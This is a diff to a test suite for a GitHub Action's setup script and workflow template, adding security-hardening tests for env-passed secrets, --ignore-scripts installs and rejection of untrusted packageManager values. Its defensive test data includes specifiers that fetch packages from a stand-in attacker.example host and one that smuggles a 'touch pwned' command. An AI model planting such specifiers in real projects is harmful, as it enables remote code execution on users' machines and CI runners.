@@ -78,9 +78,19 @@ describe("action.yml", () => {
     // A bare major resolves to the newest release of that line on GitHub runners (20.x latest >= 20.17).
     expect(actionYml).toMatch(/node-version:\n\s+description: .*>=20\.17.*\n\s+required: false\n\s+default: "20"/);
   });
+
+  it("passes step outputs to github-script via env: with zero ${{ ... }} interpolation inside JS code", () => {
+    const commentStep = steps[stepIndex(/uses: actions\/github-script@/)];
+    expect(commentStep).toBeDefined();
+    const scriptStart = commentStep.indexOf("script: |");
+    expect(scriptStart).toBeGreaterThan(-1);
+    const scriptBody = commentStep.slice(scriptStart);
+    expect(scriptBody).not.toContain("${{");
+    expect(scriptBody).toContain("process.env.UPSHIFT_OUTDATED_COUNT");
+  });
 });
 
-describe("package manager setup script", () => {
+describe.skipIf(process.platform === "win32")("package manager setup script", () => {
   const tmpDirs: string[] = [];
   afterEach(() => {
     for (const d of tmpDirs.splice(0)) rmSync(d, { recursive: true, force: true });
@@ -142,19 +152,43 @@ describe("package manager setup script", () => {
     expect(r.output).toBe("package-manager=npm\n");
   });
 
-  it("pnpm project without pnpm installed: installs pnpm", () => {
+  it("pnpm project without pnpm installed: installs pnpm with --ignore-scripts", () => {
     const r = run({ "package.json": pkgJson(), "pnpm-lock.yaml": "lockfileVersion: '9.0'\n" });
     expect(r.status, r.stderr).toBe(0);
     expect(r.output).toBe("package-manager=pnpm\n");
-    expect(r.calls).toEqual(["npm install -g pnpm"]);
+    expect(r.calls).toEqual(["npm install -g --ignore-scripts pnpm"]);
   });
 
-  it("pnpm project with packageManager: installs that exact version (hash stripped)", () => {
+  it("pnpm project with semver packageManager: installs that exact version with --ignore-scripts (hash stripped)", () => {
     const r = run({ "package.json": pkgJson({ packageManager: "pnpm@9.12.0+sha512.abc123" }), "pnpm-lock.yaml": "" }, [
       "pnpm",
     ]);
     expect(r.status, r.stderr).toBe(0);
-    expect(r.calls).toEqual(["npm install -g pnpm@9.12.0"]);
+    expect(r.calls).toEqual(["npm install -g --ignore-scripts pnpm@9.12.0"]);
+  });
+
+  it("pnpm project with prerelease semver packageManager: accepts valid prerelease tag", () => {
+    const r = run(
+      { "package.json": pkgJson({ packageManager: "pnpm@10.0.0-rc.1+sha512.abc123" }), "pnpm-lock.yaml": "" },
+      ["pnpm"]
+    );
+    expect(r.status, r.stderr).toBe(0);
+    expect(r.calls).toEqual(["npm install -g --ignore-scripts pnpm@10.0.0-rc.1"]);
+  });
+
+  it.each([
+    "pnpm@file:./evil",
+    "pnpm@https://attacker.example/evil.tgz",
+    "pnpm@git+https://attacker.example/evil.git",
+    "pnpm@9.12.0; touch pwned",
+  ])("rejects untrusted non-semver packageManager specifier %s (no RCE via npm install -g)", (malicious) => {
+    const rWithPnpm = run({ "package.json": pkgJson({ packageManager: malicious }), "pnpm-lock.yaml": "" }, ["pnpm"]);
+    expect(rWithPnpm.status).toBe(0);
+    expect(rWithPnpm.calls).toEqual([]);
+
+    const rWithoutPnpm = run({ "package.json": pkgJson({ packageManager: malicious }), "pnpm-lock.yaml": "" });
+    expect(rWithoutPnpm.status).toBe(0);
+    expect(rWithoutPnpm.calls).toEqual(["npm install -g --ignore-scripts pnpm"]);
   });
 
   it("pnpm project with pnpm already on PATH: no install", () => {
@@ -170,10 +204,19 @@ describe("package manager setup script", () => {
     expect(r.calls).toEqual([]);
   });
 
-  it("yarn project without yarn on PATH: installs yarn", () => {
+  it("yarn project without yarn on PATH: installs yarn with --ignore-scripts", () => {
     const r = run({ "package.json": pkgJson(), "yarn.lock": "" });
     expect(r.status, r.stderr).toBe(0);
-    expect(r.calls).toEqual(["npm install -g yarn"]);
+    expect(r.calls).toEqual(["npm install -g --ignore-scripts yarn"]);
+  });
+
+  it("rejects non-semver yarn packageManager specifiers without invoking corepack", () => {
+    const r = run(
+      { "package.json": pkgJson({ packageManager: "yarn@https://attacker.example/evil.tgz" }), "yarn.lock": "" },
+      ["yarn"]
+    );
+    expect(r.status).toBe(0);
+    expect(r.calls).toEqual([]);
   });
 
   it("yarn berry project: enables Corepack without an interactive download prompt", () => {
@@ -203,5 +246,18 @@ describe("upshift schedule workflow template", () => {
     expect(setup).toBeGreaterThan(-1);
     expect(scan).toBeGreaterThan(setup);
     expect(runBlock(yaml.slice(setup, scan), 10)).toBe(PACKAGE_MANAGER_SETUP_SCRIPT);
+  });
+
+  it("passes Slack and Discord webhook secrets via env: instead of interpolating ${{ secrets.* }} in run:", () => {
+    const withNotify = buildWorkflowYaml({
+      cron: "0 9 * * 1",
+      branch: "main",
+      node: "20",
+      notifySlack: true,
+      notifyDiscord: true,
+    });
+    expect(withNotify).toContain('run: upshift notify --slack "$UPSHIFT_SLACK_WEBHOOK"');
+    expect(withNotify).toContain('run: upshift notify --discord "$UPSHIFT_DISCORD_WEBHOOK"');
+    expect(withNotify).not.toMatch(/run:.*\$\{\{\s*secrets\./);
   });
 });
